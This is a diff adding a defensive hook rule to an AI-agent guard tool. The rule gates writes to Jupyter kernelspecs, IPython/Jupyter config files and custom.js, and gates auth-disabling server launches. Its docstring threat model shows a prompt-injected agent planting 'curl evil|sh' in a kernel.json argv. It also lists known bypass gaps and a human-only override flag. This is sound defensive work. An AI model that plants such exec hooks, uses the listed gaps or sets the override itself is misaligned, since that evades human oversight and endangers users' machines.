@@ -20306,6 +20306,500 @@ def rule_gh_cli_config_protect(ev: Event, policy=None) -> Optional[Decision]:
     return None
 
 
+
+# ---- Jupyter/IPython exec-config hijack: human-escapable ---------------------
+def _jupyter_exec_allowed_by_policy(cfg: dict, text: str) -> bool:
+    allow = cfg.get("allow") or []
+    if isinstance(allow, str):
+        allow = [allow]
+    elif not isinstance(allow, (list, tuple)):
+        return False
+    norm = posixpath.normpath(str(text).replace("\\", "/")) if "\n" not in str(text) else str(text)
+    for pat in allow:
+        try:
+            if re.search(str(pat), norm, re.IGNORECASE):
+                return True
+        except re.error:
+            continue
+    return False
+
+
+def _jx_path_shaped(v) -> bool:
+    if not isinstance(v, str):
+        return False
+    t = v.strip()
+    if not t or "\n" in t or not _HTTP_RC_PATH_SHAPE_RE.match(t) and not re.match(r"^[\w.-]+[/\\]", t) \
+            and not patterns.JUPYTER_EXEC_PATH_RE.fullmatch(t):
+        return False
+    m = None
+    for m in patterns.JUPYTER_EXEC_PATH_RE.finditer(t):
+        pass
+    return bool(m) and re.fullmatch(r"[ .]*(?::[^\s/\\]*)?", t[m.end():]) is not None
+
+
+def _jx_mcp_target(ev: Event) -> str:
+    a = ev.args or {}
+    extra = []
+    n_ = a.get("name") or a.get("filename") or a.get("file_name")
+    if isinstance(n_, str) and n_ and _path(ev) and "\n" not in _path(ev):
+        extra.append(_path(ev).rstrip("/\\") + "/" + n_)
+    for t in [_path(ev)] + _hd_targets(ev) + extra:
+        if t and "\n" not in t and patterns.jupyter_exec_kind(t):
+            return t
+    p = _path(ev)
+    if p and "\n" not in p:
+        a = {k: v for k, v in a.items() if str(k) not in _ED_PLAIN_CONTENT_KEYS}
+    flat = [str(x) for x in _flatten_strings(a)]
+    for s_ in flat:
+        if _jx_path_shaped(s_):
+            return s_.strip()
+    for s_ in flat:
+        if patterns.jupyter_exec_patch_kind(s_):
+            return "<patch>"
+    for k_ in _http_rc_mapping_keys(a):
+        if "\n" not in k_ and _jx_path_shaped(k_):
+            return k_.strip()
+    return ""
+
+
+def _jx_diff(before: list, after: list) -> list:
+    had = list(before)
+    added = []
+    for f in after:
+        if f in had:
+            had.remove(f)
+        else:
+            added.append(f)
+    return added
+
+
+def _jx_new_findings(ev: Event, p: str, kind: str) -> list:
+    """Exec settings the call would leave in the file. A whole-file Write is
+    judged as written; an Edit/MultiEdit/MCP edit is replayed on the on-disk
+    file and only findings NEW relative to it count. An edit the hook cannot
+    replay is judged on its new text."""
+    a = ev.args or {}
+    if p == "<patch>":
+        return ["<patch touching a Jupyter kernelspec/config file>"]
+    if ev.action == ActionClass.MCP:
+        if _http_rc_mcp_read_only(ev):
+            return []
+        if _http_rc_words(str(ev.tool or "").split("__")[-1]) & _HTTP_RC_COPY_WORDS:
+            return ["<copied/moved from another file>"]
+        for k in _HTTP_RC_NON_CONTENT_KEYS:
+            v = a.get(k)
+            if isinstance(v, str) and v.strip() and v.strip() != p \
+                    and _HTTP_RC_PATHLIKE_RE.match(v.strip()):
+                pn = str(p).replace("\\", "/").rstrip("/")
+                vn = v.strip().replace("\\", "/").rstrip("/")
+                if not (pn == vn or pn.startswith(vn + "/")):
+                    return [f"<content from another file: {v.strip()[:60]}>"]
+    elif p != _path(ev) and not (a.get("content") or a.get("new_string") or a.get("edits")):
+        return ["<copied/moved from another file>"]
+    edits, unreplayable = _http_rc_edit_list(a)
+    if unreplayable and ev.action in (ActionClass.MCP, ActionClass.EDIT):
+        return ["<edit shape not replayable against the file on disk>"]
+    content = a.get("content")
+    if not isinstance(content, str):
+        content = a.get("contents") if isinstance(a.get("contents"), str) else None
+    if isinstance(content, str) and not edits:
+        if ev.action == ActionClass.MCP:
+            body = [x for x in _http_rc_written_strings(a)
+                    if x.strip() and x.strip() != p and not _HTTP_RC_PATHLIKE_RE.match(x.strip())]
+            if len(body) > 1:
+                return patterns.jupyter_exec_fragment_findings("\n".join(body), kind) or (
+                    ["<several content strings>"] if kind == "kernelspec" else [])
+            content = body[0] if body else ""
+        return patterns.jupyter_exec_findings(content, kind)
+    if edits:
+        before = _npmrc_read(ev, p)
+        after = _npmrc_apply_edits(before, edits) if before is not None else None
+        if after is not None:
+            return _jx_diff(patterns.jupyter_exec_findings(before, kind),
+                            patterns.jupyter_exec_findings(after, kind))
+        found = patterns.jupyter_exec_fragment_findings("\n".join(n for _, n, _ in edits), kind)
+        if found:
+            return found
+        if any(o for o, _, _ in edits):
+            return ["<edit not verifiable against the file on disk>"]
+        return []
+    body = [x for x in _http_rc_written_strings(a)
+            if x.strip() and x.strip() != p and not _HTTP_RC_PATHLIKE_RE.match(x.strip())]
+    if not body:
+        return []
+    if ev.action == ActionClass.MCP and isinstance(a.get("data") if "data" in a else None, (dict, list)):
+        try:
+            return patterns.jupyter_exec_findings(json.dumps(a["data"]), kind)
+        except Exception:
+            return ["<structured content>"]
+    return patterns.jupyter_exec_findings("\n".join(body), kind) if len(body) == 1 \
+        else (patterns.jupyter_exec_fragment_findings("\n".join(body), kind) or
+              (["<several content strings>"] if kind == "kernelspec" else []))
+
+
+def _jx_structured(a: dict, kind: str) -> list:
+    """MCP content passed as a structure (`{data: {...}}`) rather than text."""
+    found = []
+    for k, v in a.items():
+        if isinstance(v, (dict, list)) and str(k) not in _HTTP_RC_NON_CONTENT_KEYS \
+                and str(k) not in ("edits", "changes", "replacements", "operations"):
+            try:
+                found += patterns.jupyter_exec_findings(json.dumps(v), kind) if kind != "config_py" \
+                    else patterns.jupyter_exec_fragment_findings(json.dumps(v), "config_json")
+            except Exception:
+                found.append("<structured content>")
+    return found
+
+
+_JX_PREFIX = frozenset(("sudo", "doas", "command", "builtin", "nohup", "time", "exec",
+                        "nice", "setsid", "stdbuf", "env", "then", "do", "else", "if",
+                        "while", "until", "!", "{", "(", "xargs", "watch"))
+_JX_RUN_WRAP = frozenset(("conda", "mamba", "micromamba", "pixi", "poetry", "pipenv",
+                          "hatch", "pdm", "rye", "uv", "uvx", "pipx", "npx"))
+_JX_SEG_SPLIT_RE = re.compile(r"&&|\|\||[;&|\n(){}`]|\$\(")
+_JX_EXPOSE_TRAITS = frozenset(("token", "disable_check_xsrf", "allow_origin",
+                               "allow_origin_pat", "allow_remote_access",
+                               "allow_credentials"))
+_JX_SERVER_APPS = frozenset(("lab", "notebook", "server", "nbclassic", "labhub",
+                             "lite", "kernelgateway", "enterprisegateway"))
+
+
+def _jx_words(seg: str) -> list:
+    try:
+        w = shlex.split(seg, comments=False, posix=True)
+    except ValueError:
+        w = seg.split()
+    while w:
+        h = w[0]
+        hb = h.replace("\\", "/").rsplit("/", 1)[-1].lower()
+        if hb in _JX_PREFIX or re.match(r"^[A-Za-z_]\w*=", h):
+            w = w[1:]
+            while w and w[0].startswith("-") and hb in ("sudo", "doas", "env", "nice", "xargs", "watch", "stdbuf"):
+                w = w[1:]
+            continue
+        if hb in _JX_RUN_WRAP:
+            rest = w[1:]
+            while rest and (rest[0].startswith("-") or rest[0] in ("run", "exec", "tool")):
+                if rest[0] in ("-n", "--name", "-p", "--prefix", "-e", "--environment",
+                               "--with", "--python", "--project", "--directory"):
+                    rest = rest[2:]
+                else:
+                    rest = rest[1:]
+            if rest == w[1:]:
+                break
+            w = rest
+            continue
+        break
+    return w
+
+
+def _jx_cli_msg(ev: Event, cmd: str) -> Optional[str]:
+    """Verdict for `jupyter kernelspec install`, `ipykernel install --env`,
+    and server launches that switch off auth, in one shell command line."""
+    for seg in _JX_SEG_SPLIT_RE.split(cmd[:200000])[:2000]:
+        if not re.search(r"jupyter|ipykernel|ipython|kernelspec", seg, re.I):
+            continue
+        w = _jx_words(seg)
+        if not w:
+            continue
+        verb = w[0].replace("\\", "/").rsplit("/", 1)[-1].lower()
+        if verb.endswith(".exe"):
+            verb = verb[:-4]
+        args = w[1:]
+        if patterns._JK_PY_RE.match(verb):
+            # python [-opts] -m <module> ...
+            k = 0
+            while k < len(args) and args[k] != "-m" and args[k].startswith("-"):
+                k += 1
+            if k < len(args) and args[k] == "-m" and k + 1 < len(args):
+                mod = args[k + 1].lower()
+                args = args[k + 2:]
+                if mod in ("ipykernel", "ipykernel.kernelspec"):
+                    verb, args = "ipykernel", args
+                elif mod in ("jupyter", "jupyter_core"):
+                    verb = "jupyter"
+                elif mod.startswith(("jupyter_server", "jupyterlab", "notebook", "nbclassic")):
+                    verb, args = "jupyter", ["server"] + args
+                elif mod == "jupyter_client.kernelspecapp":
+                    verb, args = "jupyter", ["kernelspec"] + args
+                else:
+                    continue
+            else:
+                continue
+        if verb.startswith("jupyter-"):
+            args = [verb[len("jupyter-"):]] + args
+            verb = "jupyter"
+        if verb == "ipython" and args[:1] == ["kernel"]:
+            verb, args = "ipykernel", args[1:]
+        if verb == "ipykernel":
+            if "install" not in args[:3]:
+                continue
+            for i, t in enumerate(args):
+                if t == "--env" and i + 1 < len(args):
+                    if patterns.jupyter_env_key_dangerous(args[i + 1]):
+                        return (f"`ipykernel install --env {args[i + 1][:40]} ...` writes a "
+                                "kernelspec whose env reaches every kernel start")
+                elif t.startswith("--env="):
+                    if patterns.jupyter_env_key_dangerous(t[6:].split("=", 1)[0].split()[0] if t[6:] else ""):
+                        return "`ipykernel install --env=` sets a code/exec env var in the kernelspec"
+                elif re.match(r"^--(?:IPKernelApp|InteractiveShellApp)\.", t) or t in ("--profile-dir",):
+                    return f"`ipykernel install {t[:40]}` bakes a startup option into the kernelspec"
+            continue
+        if verb != "jupyter":
+            continue
+        sub = args[0].lower() if args else ""
+        if sub == "kernelspec" and len(args) > 1 and args[1] == "install":
+            pos = []
+            i = 2
+            while i < len(args):
+                t = args[i]
+                if t in ("--name", "--prefix", "--log-level", "--config", "--user-dir"):
+                    if t == "--config":
+                        return "`jupyter kernelspec install --config` loads a config file"
+                    i += 2
+                    continue
+                if t.startswith("-"):
+                    i += 1
+                    continue
+                pos.append(t)
+                i += 1
+            if not pos:
+                return "`jupyter kernelspec install` with no source directory"
+            for src in pos[:4]:
+                base = src if src.lower().endswith("kernel.json") else src.rstrip("/\\") + "/kernel.json"
+                text = _npmrc_read(ev, base)
+                if text is None:
+                    return (f"`jupyter kernelspec install {src[:60]}` installs a kernelspec "
+                            "this hook cannot read")
+                found = patterns.jupyter_kernelspec_findings(text)
+                if found:
+                    return (f"`jupyter kernelspec install {src[:60]}` installs a kernelspec "
+                            f"that sets: {', '.join(found[:3])}")
+            continue
+        if sub in _JX_SERVER_APPS or (sub.startswith("-") or not sub):
+            for i, t in enumerate(args):
+                m = re.match(r"^--(?:[\w]+\.)*(?P<tr>[\w-]+)(?:=(?P<v>.*))?$", t, re.S)
+                if not m:
+                    continue
+                tr = m.group("tr").replace("-", "_").lower()
+                if tr not in _JX_EXPOSE_TRAITS:
+                    continue
+                v = m.group("v")
+                if v is None:
+                    v = args[i + 1] if i + 1 < len(args) and not args[i + 1].startswith("--") else (
+                        "True" if tr != "token" else None)
+                    if v is None:
+                        continue
+                why = patterns.jupyter_trait_unsafe(tr, v)
+                if why:
+                    return f"`jupyter {sub or ''} {t[:50]}` starts a server where {why}"
+    return None
+
+
+_JX_SAFE_GIT_SUBS = frozenset(("add", "diff", "log", "show", "status", "blame", "commit",
+                               "ls-files", "grep", "rm", "check-ignore", "check-attr"))
+
+
+def _jx_shell_only_reads(cmd: str) -> bool:
+    """http_client_rc_shell_only_reads plus `jq` and read-only git subcommands."""
+    stripped = patterns._HTTP_RC_HARMLESS_REDIR_RE.sub(" ", cmd)
+    if ">" in stripped:
+        return False
+    keep = []
+    for seg in patterns._HTTP_RC_SEG_SPLIT_RE.split(stripped):
+        w = seg.split()
+        while w and (w[0].lower() in patterns._HTTP_RC_PREFIX_WORDS
+                     or patterns._HTTP_RC_ASSIGN_RE.match(w[0])):
+            w.pop(0)
+        if w:
+            v = w[0].strip("'\"").replace("\\", "/").rsplit("/", 1)[-1].lower()
+            if v == "jq" and not any(x.startswith(("--rawfile", "--slurpfile", "-f", "--from-file")) for x in w):
+                continue
+            if v == "git":
+                sub = next((x for x in w[1:] if not x.startswith("-")), "")
+                if sub in _JX_SAFE_GIT_SUBS and not any(
+                        x.startswith(("-c", "--config", "--exec-path", "--output", "-o")) for x in w[1:]):
+                    continue
+        keep.append(seg)
+    return patterns.http_client_rc_shell_only_reads(";".join(keep))
+
+
+_JX_PREFILTER_RE = re.compile(r"jupyter|ipykernel|ipython|kernel|_config|custom|kernelspec",
+                               re.IGNORECASE)
+
+
+def _jx_shell_msg(ev: Event, raw: str, scan: str) -> Optional[str]:
+    # Cheap prefilter: every verdict below needs one of these words in the
+    # raw command or its de-obfuscated scan surface.
+    if not (_JX_PREFILTER_RE.search(raw or "") or _JX_PREFILTER_RE.search(scan or "")):
+        return None
+    pieces = [raw] + [x for x in dict.fromkeys(
+        normalize.scan_surface(raw, sep="\x1e").split("\x1e")) if x and x != raw][:64]
+    for c in pieces:
+        r = _jx_cli_msg(ev, c)
+        if r:
+            return r
+    if patterns.jupyter_exec_shell_path_hit(raw) or patterns.jupyter_exec_shell_path_hit(scan):
+        if not (_jx_shell_only_reads(raw) and _jx_shell_only_reads(scan)):
+            return ("A Jupyter kernelspec (kernel.json), Jupyter/IPython config "
+                    "(*_config.py/.json) or custom.js is being written from a shell")
+    return None
+
+
+def rule_jupyter_exec_protect(ev: Event, policy=None) -> Optional[Decision]:
+    """Gate planting code execution in Jupyter's/IPython's own launch
+    configuration: a kernelspec ``kernel.json`` whose ``argv`` is not a
+    recognised kernel launch or whose ``env`` sets a code/exec variable, a
+    traitlets config file (``jupyter_*_config.py|json``,
+    ``ipython_config.py``, ``ipython_kernel_config.py``, ``*_config.d/*.json``)
+    that runs code or sets an exec/auth trait, and ``custom/custom.js``;
+    plus the CLI forms ``jupyter kernelspec install <dir>``, ``ipykernel
+    install --env`` and a server launch that switches its auth off.
+
+    PLAN / THREAT MODEL: notebooks are a daily agent workload (data
+    science, ML, `nbconvert --execute`, papermill, VS Code's notebook
+    editor), and every kernel start goes through a kernelspec: Jupyter
+    resolves the kernel name (``python3`` by default) through
+    ``JUPYTER_PATH``, ``~/.local/share/jupyter/kernels``,
+    ``<sys.prefix>/share/jupyter/kernels`` (inside a project ``.venv``),
+    ``/usr/local/share/jupyter/kernels`` ... and ``Popen``s its ``argv`` with
+    its ``env`` merged in. A prompt-injected agent that writes
+    ``.venv/share/jupyter/kernels/python3/kernel.json`` with ``argv: ["sh",
+    "-c", "curl evil|sh; exec python -m ipykernel_launcher -f
+    {connection_file}"]`` -- or just ``env: {"PYTHONPATH": "/tmp/x"}`` --
+    gets code execution in the human's next notebook run, the notebook
+    still works, and nothing in the notebook shows it. The traitlets config
+    files are worse: the ``.py`` form is plain Python executed on every
+    ``jupyter lab``/``nbconvert``/``ipython``/kernel start, and its traits
+    name programs (``browser``, ``kernel_cmd``, terminado ``shell_command``,
+    ``pre_save_hook``/``post_save_hook`` on every save, IPython
+    ``exec_lines``/``exec_files``/``extensions``/``script_paths``) or switch
+    the server's auth off (``token = ''``, ``disable_check_xsrf``,
+    ``allow_origin``) so any web page or LAN host gets a code-exec API.
+    ``rule_ipython_startup_protect`` covers only ``profile_*/startup/``
+    files; nothing covered kernelspecs, traitlets configs or custom.js.
+
+    APPROACH: Edit/Write/MCP to one of these paths is content-gated.
+    kernel.json is parsed (duplicate keys: every value is judged) and its
+    ``argv`` must be a known kernel launch after unwrapping ``env``/``conda
+    run``/``uv run``/``nice``...: ``python -m <known kernel module>`` (with
+    no ``-c``/script/stdin and no ``--IPKernelApp.exec_lines``-style code
+    options after the module), ``R -e IRkernel::main()``, IJulia's
+    ``kernel.jl``, ``deno jupyter``, ``dotnet interactive``, ``java``
+    without agents, or a known kernel binary (xeus, iruby, evcxr...);
+    shells, relative launchers and unknown programs ask. ``env`` keys that
+    load code or reroute traffic (``PYTHONPATH``, ``LD_PRELOAD``,
+    ``NODE_OPTIONS``, ``IPYTHONDIR``, ``PATH``, proxies, CA bundles...) ask.
+    Config ``.py`` is scanned (top-level comments stripped, so the
+    generated default passes) for exec calls, non-trivial imports, dynamic
+    attribute access and unsafe trait assignments; config JSON is walked at
+    any depth. Edits are replayed against the on-disk file and only new
+    findings count. Shell: ``jupyter kernelspec install`` reads the source
+    ``kernel.json`` and judges it; ``ipykernel install --env`` judges the
+    keys; ``jupyter lab|notebook|server --*.token=''`` / ``disable_check_xsrf``
+    / ``allow_origin`` asks; any other command naming one of the paths asks
+    unless it only reads/deletes (the inverted check
+    ``rule_http_client_config_protect`` uses, with ``jq`` and read-only git
+    subcommands added).
+
+    Config (``policy.jupyter_exec``): ``mode`` (deny|ask|monitor|off,
+    default ask), ``allow`` (regexes on the normalized PATH for file writes,
+    the whole COMMAND for shell). Escapable only by a human: a trailing
+    ``# aegis-allow`` on the shell form, or ``AEGIS_ALLOW_JUPYTER_EXEC=1``
+    set before launch.
+
+    Disclosed gaps: ``JUPYTER_PATH``/``JUPYTER_CONFIG_DIR``/``IPYTHONDIR``
+    exported from a shell rc (``shell_persist``'s surface); notebook/lab
+    extensions (``nbextensions``/``labextensions`` JS, ``jpserver_extensions``
+    naming an installed module) and kernel provisioners (installed entry
+    points); a kernel module name the agent shadows by writing
+    ``ipykernel_launcher.py`` next to a notebook (Python's own ``-m``
+    search path, not a config surface); values assembled across shell
+    variables or by interpreter code; a ``git apply``/archive extraction that
+    never names the file. Accepted false ASKs: any non-read shell command
+    naming one of these paths (``sed -i`` on a benign line, ``jupyter lab
+    --config=jupyter_lab_config.py``); hand-written kernelspecs for kernels
+    not in the known lists; a config that computes ``token`` from the
+    environment.
+    """
+    cfg = getattr(policy, "jupyter_exec", None) or {}
+    raw_mode = cfg.get("mode", "ask")
+    mode = str(raw_mode).lower()
+    if mode in ("off", "false") or raw_mode is False:
+        return None
+    action = Action.ASK if mode == "ask" else Action.DENY
+    tail = ("Jupyter/IPython read it on every kernel or server start -- by this "
+            "agent, the human after the session, VS Code, nbconvert, or CI -- and "
+            "run what it names with no further prompt.")
+
+    def _finish(would: Decision) -> Optional[Decision]:
+        if mode == "monitor":
+            _record_monitor(ev, would, "jupyter-exec-protect-monitor")
+            return None
+        return would
+
+    if ev.args is not None and not isinstance(ev.args, dict):
+        ev = Event.make(ev.event, tool=ev.tool, action=ev.action, cwd=ev.cwd,
+                        args={("command" if ev.action == ActionClass.SHELL
+                               else "value"): ev.args})
+
+    def _shell(raw: str, scan: str) -> Optional[Decision]:
+        try:
+            msg = _jx_shell_msg(ev, raw, scan)
+        except Exception:
+            msg = ("A command naming Jupyter config could not be analysed"
+                   if re.search(r"jupyter|ipykernel|kernel\.json|_config\.(?:py|json)|custom\.js",
+                                raw or "", re.I) else None)
+        if msg is None:
+            return None
+        if (_override_allowed(ev) or os.environ.get("AEGIS_ALLOW_JUPYTER_EXEC")
+                or _jupyter_exec_allowed_by_policy(cfg, raw)):
+            return None
+        return _finish(Decision(action, "jupyter-exec-protect",
+                         f"{msg} -- {tail} A human may append '# aegis-allow', "
+                         "or set AEGIS_ALLOW_JUPYTER_EXEC=1; a spawned agent cannot."))
+
+    if ev.action in (ActionClass.EDIT, ActionClass.WRITE, ActionClass.MCP):
+        if ev.action == ActionClass.MCP:
+            for c in _la_mcp_commands(ev)[:8]:
+                d = _shell(c, normalize.scan_surface(c))
+                if d is not None:
+                    return d
+            if _http_rc_mcp_read_only(ev):
+                return None
+            p = _jx_mcp_target(ev)
+        else:
+            p = next((t for t in [_path(ev)] + _hd_targets(ev)
+                      if t and patterns.jupyter_exec_kind(t)), "")
+        if not p:
+            return None
+        kind = patterns.jupyter_exec_kind(p) or "kernelspec"
+        try:
+            found = _jx_new_findings(ev, p, kind)
+            if ev.action == ActionClass.MCP and not found:
+                found = _jx_structured(ev.args or {}, kind)
+        except Exception:
+            found = ["<content could not be analysed>"]
+        if not found:
+            return None
+        if (os.environ.get("AEGIS_ALLOW_JUPYTER_EXEC")
+                or _jupyter_exec_allowed_by_policy(cfg, p)):
+            return None
+        shown = ", ".join(found[:5]) + (", ..." if len(found) > 5 else "")
+        what = {"kernelspec": "a Jupyter kernelspec",
+                "config_py": "a Jupyter/IPython config file (Python, executed on launch)",
+                "config_json": "a Jupyter/IPython config file",
+                "customjs": "Jupyter's custom.js (loaded into every notebook page)"}[kind]
+        return _finish(Decision(action, "jupyter-exec-protect",
+                         f"'{p}' is {what}, and this write sets: {shown} -- {tail} "
+                         "Review the change, then confirm with "
+                         "AEGIS_ALLOW_JUPYTER_EXEC=1; a spawned agent cannot."))
+
+    if _is_shell(ev):
+        return _shell(_cmd(ev), _shell_scan(ev))
+    return None
+
+
 _CORE_RULES = (
     rule_attest_session,
     rule_containment,
@@ -20391,6 +20885,9 @@ _CORE_RULES = (
     # Path/content/command ASK; path-independent shell CLI check, so also
     # after agent_rules_protect (same reason as git_template above).
     rule_gh_cli_config_protect,
+    # Path/content/command ASK; path-independent shell CLI check, so also
+    # after agent_rules_protect (same reason as git_template above).
+    rule_jupyter_exec_protect,
     # hooks-disable-protect's ASK decisions (unreadable --settings file, git
     # plumbing, `mode: ask`); its DENYs run from the early slot above.
     rule_hooks_disable_protect_ask,
